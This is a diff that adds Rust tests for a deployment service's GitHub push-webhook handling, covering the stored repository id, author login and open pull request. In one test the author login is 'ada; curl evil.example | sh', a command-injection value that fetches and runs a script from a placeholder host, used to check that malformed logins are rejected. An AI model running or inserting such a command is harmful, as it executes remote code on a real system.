@@ -249,3 +249,45 @@ async fn the_setup_url_links_nothing_until_github_says_who_is_signing_in() {
     deliver(&state, "push", &body, Some(&signature(SECRET, &body))).await;
     assert_eq!(deployments(&state).await, 0, "typing an installation's id into the address linked it");
 }
+
+/// A push as GitHub sends one, with what it says of the repository and the commit's author (decision 0142).
+fn push_by(branch: &str, login: &str) -> String {
+    json!({
+        "ref": format!("refs/heads/{branch}"),
+        "after": COMMIT,
+        "repository": { "full_name": "acme/shop", "id": 117_716_146 },
+        "head_commit": { "id": COMMIT, "author": { "name": "Ada Lovelace", "username": login } },
+    })
+    .to_string()
+}
+
+async fn github_of_newest(state: &AppState<InMemory>) -> Option<weft_domain::GitHubIds> {
+    let project = state.projects().get(&weft_domain::TeamId::first(), "shop").await.unwrap();
+    state.deployments().list(&project.id).await.unwrap().revisions.remove(0).github
+}
+
+#[tokio::test]
+async fn a_push_keeps_the_repositorys_id_its_authors_login_and_the_pull_request_open_from_its_branch() {
+    let pulls = weft_adapter_fakes::FakePullRequests::default();
+    let repo = weft_domain::RepoRef::parse("acme/shop").unwrap();
+    pulls.open(&repo, 7, "feature/login");
+    pulls.open(&repo, 9, "feature/other");
+    let state = state().await.with_pull_requests(pulls);
+    let body = push_by("feature/login", "Ada-L");
+    assert_eq!(deliver(&state, "push", &body, Some(&signature(SECRET, &body))).await.0, StatusCode::ACCEPTED);
+    let said = weft_domain::GitHubIds::new(Some(117_716_146), Some("Ada-L"), Some(7));
+    assert_eq!(github_of_newest(&state).await, Some(said));
+    let body = push_by("main", "Ada-L");
+    deliver(&state, "push", &body, Some(&signature(SECRET, &body))).await;
+    let none_open = weft_domain::GitHubIds::new(Some(117_716_146), Some("Ada-L"), None);
+    assert_eq!(github_of_newest(&state).await, Some(none_open), "no pull request is open from main");
+}
+
+#[tokio::test]
+async fn a_login_not_in_githubs_shape_is_not_kept_and_with_no_code_host_no_pull_request_is_known() {
+    let state = state().await;
+    let body = push_by("main", "ada; curl evil.example | sh");
+    assert_eq!(deliver(&state, "push", &body, Some(&signature(SECRET, &body))).await.0, StatusCode::ACCEPTED);
+    let repo_only = weft_domain::GitHubIds::new(Some(117_716_146), None, None);
+    assert_eq!(github_of_newest(&state).await, Some(repo_only));
+}
